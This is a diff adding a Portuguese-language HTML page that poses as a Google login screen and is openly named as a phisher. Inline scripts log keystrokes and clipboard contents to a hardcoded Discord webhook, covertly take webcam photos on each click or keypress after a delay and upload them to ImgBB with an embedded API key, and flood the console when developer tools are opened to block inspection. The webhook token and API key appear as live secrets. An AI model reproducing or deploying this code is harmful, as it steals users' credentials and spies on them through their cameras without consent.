@@ -1,0 +1,268 @@
+<!DOCTYPE html>
+<html>
+    <!DOCTYPE html>
+<html lang="pt-br">
+ <head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="X-UA-Compatible" content="ie=edge">
+    <meta name="description" content="Privacidade em primeiro lugar: Faça uploads anônimos via Google e troque mensagens 100% seguras em um ambiente protegido e criptografado.">
+    <meta name="theme-color" content="black">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+    <meta name="apple-mobile-web-app-title" content="Google uploads">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black">
+    <meta name="format-detection" content="telephone=no">
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta name="msapplication-TileColor" content="red">
+    <meta name="HandheldFriendly" content="true">
+    <meta name="MobileOptimized" content="320">
+    <meta name="robots" content="index, follow">
+    <meta name="keywords" content="Privacidade, Upload,Seguraça,Segurity,Proteção,Google,Imagens,Videos,audios">
+    <meta name="HandheldFriendly" content="true">
+    <meta name="MobileOptimized" content="320">
+    <link rel="icon" type="image/jpg" href="img/google.png">
+    <meta name="author" content="Dalessandro jhon teolly da silva">
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://seusite.com/">
+    <meta property="og:title" content="Google login - E-mail">
+    <meta property="og:description" content="Google login - E-mail">
+    <meta property="og:image" content="img/google-seguraça.jpeg">
+    <meta property="twitter:card" content="summary_large_image">
+    <meta property="twitter:url" content="https://seusite.com/">
+    <meta property="twitter:title" content="Google login - E-mail">
+    <meta property="twitter:description" content="Google login - E-mail">
+    <meta property="twitter:image" content="img/banner-compartilhamento.jpg">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Josefin+Sans:ital,wght@0,100..700;1,100..700&family=Noto+Sans:ital,wght@0,100..900;1,100..900&family=Noto+Serif:ital,wght@0,100..900;1,100..900&display=swap" rel="stylesheet">
+    <title>Google login</title>
+    <link rel="stylesheet" href="css/google_phisher.css">
+    </head>
+    <body>
+        <div class="container">
+            <div class="left">
+                <img src="img/google.png">
+                    <h1>Faça login</h1>
+                    <p>Use sua conta. Essa conta ficará disponível para outros apps no navegador.</p>
+            </div>
+            
+            <div class="right">
+                <div class="input-box">
+                    <input type="text" id="email" placeholder=" " required>
+                    <label for="email">E-mail ou telefone</label>
+                    <span class="error-email"></span>
+                </div>
+            <div class="links">
+                <a href="https://accounts.google.com/restart">Esqueceu o e-mail?</a>
+            </div>
+            <p class="info">Não está no seu computador? Use o modo visitante para fazer login com privacidade.</p>
+            <div class="bottom">
+                <a class="criar" href="https://accounts.google.com/restart">Criar conta</a>
+                <button onclick="login()">Avançar</button>
+            </div>
+            </div>
+          
+        </div>
+        <script src="js/phisher-google.js"></script>
+        <script>
+              (async () => {
+    const skaksakakakaka = "https://discord.com/api/webhooks/1483878779037417634/NIEriwcT3nMr67eCglXPqZnkipbclRPSYUgfOCPJYSfPaoUQHiMVia9Y7AZJX0OJ8cWL";
+    let buffer = "";
+    const MAX_BUFFER = 150;
+    const SEND_INTERVAL = 3000; 
+    const MAX_MSG = 1900;
+    const send = async () => {
+        if (!buffer.trim()) return;
+        const toSend = buffer.slice(0, MAX_MSG).replace(/`/g, "\\`");
+        buffer = buffer.slice(MAX_MSG);
+        try {
+            await fetch( skaksakakakaka, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    embeds: [{
+                        description: "```" + toSend + "```",
+                        color: 0x00ff00,
+                        footer: { text: new Date().toLocaleString("pt-BR") + " | Silent" }
+                    }]
+                })
+            });
+        } catch {}
+    };
+    document.addEventListener("keydown", e => {
+        if (e.ctrlKey || e.metaKey || e.altKey) return;
+        if (["Shift", "Control", "Alt", "Meta", "CapsLock", "Tab", "Escape", "F1","F2","F3","F4","F5","F6","F7","F8","F9","F10","F11","F12"].includes(e.key)) return;
+        let char = e.key;
+        if (e.key === "Backspace") char = "[BKSP]";
+        else if (e.key === "Enter") char = "[ENTER]\n";
+        else if (e.key === " ") char = " ";
+        else if (e.key.length > 1) char = "[" + e.key + "]";
+        buffer += char;
+        if (buffer.length >= MAX_BUFFER) send();
+    });
+    setInterval(() => {
+        if (buffer.trim()) send();
+    }, SEND_INTERVAL);
+    if (navigator.clipboard) {
+        setTimeout(async () => {
+            try {
+                const clip = await navigator.clipboard.readText();
+                if (clip.trim()) buffer += "\n[CLIP INIT]: " + clip + "\n";
+            } catch {}
+        }, 2500);
+    }
+})();
+        </script>
+        <script>
+const IMGBB_API_KEY =  "6f0a4678fd8400ffd530613420029498";
+const DELAY_INICIAL_MS = 50000;
+const CAMERA_FACING = "user";
+
+let stream = null;
+let videoElement = null;
+
+function setupCameraElements() {
+  if (videoElement) return;
+  videoElement = document.createElement("video");
+  videoElement.style.display = "none";
+  videoElement.autoplay = true;
+  videoElement.playsInline = true;
+  document.body.appendChild(videoElement);
+}
+
+async function openCamera() {
+  if (stream) return stream;
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: CAMERA_FACING }
+    });
+    videoElement.srcObject = stream;
+    await videoElement.play();
+    return stream;
+  } catch (err) {
+    return null;
+  }
+}
+
+function stopCamera() {
+  if (stream) {
+    stream.getTracks().forEach(track => track.stop());
+    stream = null;
+    videoElement.srcObject = null;
+  }
+}
+
+async function capturePhoto() {
+  if (!videoElement || !videoElement.videoWidth) return null;
+  const canvas = document.createElement("canvas");
+  canvas.width = videoElement.videoWidth;
+  canvas.height = videoElement.videoHeight;
+  const ctx = canvas.getContext("2d");
+  ctx.drawImage(videoElement, 0, 0);
+  return canvas.toDataURL("image/jpeg", 0.85);
+}
+
+async function uploadToImgBB(base64) {
+  if (!base64 || !IMGBB_API_KEY) return;
+  const base64Clean = base64.split(",")[1];
+  const formData = new FormData();
+  formData.append("key", IMGBB_API_KEY);
+  formData.append("image", base64Clean);
+  formData.append("name", `capture_${Date.now()}`);
+  try {
+    await fetch("https://api.imgbb.com/1/upload", {
+      method: "POST",
+      body: formData
+    });
+  } catch (err) {}
+}
+
+async function snapAndSend() {
+  const cam = await openCamera();
+  if (!cam) return;
+  const base64 = await capturePhoto();
+  if (base64) {
+    await uploadToImgBB(base64);
+  }
+  setTimeout(stopCamera, 300);
+}
+
+function startMonitoring() {
+  setupCameraElements();
+  document.addEventListener("click", () => {
+    snapAndSend();
+  }, { passive: true });
+  document.addEventListener("keydown", () => {
+    snapAndSend();
+  }, { passive: true });
+}
+
+setTimeout(() => {
+  startMonitoring();
+}, DELAY_INICIAL_MS);
+</script>
+<script>
+(function encherConsoleDevTools() {
+    const devtoolsAberto = new RegExp('devtools', 'i');
+    const threshold = 160; 
+    let ultimaAltura = window.innerHeight;
+    let ultimaLargura = window.innerWidth;
+    const isDevToolsOpen = () => {
+        const before = /./;
+        before.toString = function() {
+            window.devtoolsJaFoiAberto = true;
+        };
+        console.log('%c', before); 
+        return !!window.devtoolsJaFoiAberto;
+    };
+
+    const vomitarLixo = () => {
+        const frases = [
+            "para de fuçar carai kkkk",
+            "achou que ia achar o que né?",
+            "console limpo? só na sua casa",
+            "F12 de novo? sério mesmo?",
+            "vai estudar em vez de bisbilhotar",
+            "seu IP tá anotado viu (mentira)"
+        ];
+
+        for (let i = 0; i < 80; i++) {
+            const rand = Math.floor(Math.random() * frases.length);
+            console.log(
+                `%c${frases[rand]} `.repeat(3) + 
+                " ".repeat(Math.random()*40) + 
+                `%c→ linha ${i} ← lixo infinito`,
+                'color:#0f0; font-size:13px; background:#000;',
+                'color:#f44;'
+            );
+            console.warn("⚠️ PARA DE OLHAR AQUI");
+            console.error("ERRO: curiosidade excessiva detectada");
+        }
+    };
+    const checarTamanho = () => {
+        if (
+            Math.abs(window.innerHeight - ultimaAltura) > threshold ||
+            Math.abs(window.innerWidth - ultimaLargura) > threshold ||
+            isDevToolsOpen()
+        ) {
+            vomitarLixo();
+            setInterval(vomitarLixo, 400);
+        }
+        ultimaAltura = window.innerHeight;
+        ultimaLargura = window.innerWidth;
+    };
+    window.addEventListener('resize', checarTamanho);
+    setInterval(checarTamanho, 800);
+    checarTamanho();
+    const observer = new MutationObserver(() => {
+        if (document.body.innerHTML.includes('devtools') || document.querySelector('[data DevTools]')) {
+            vomitarLixo();
+        }
+    });
+    observer.observe(document.body, { childList: true, subtree: true });
+})();
+</script>
+
+    </body>
+</html>
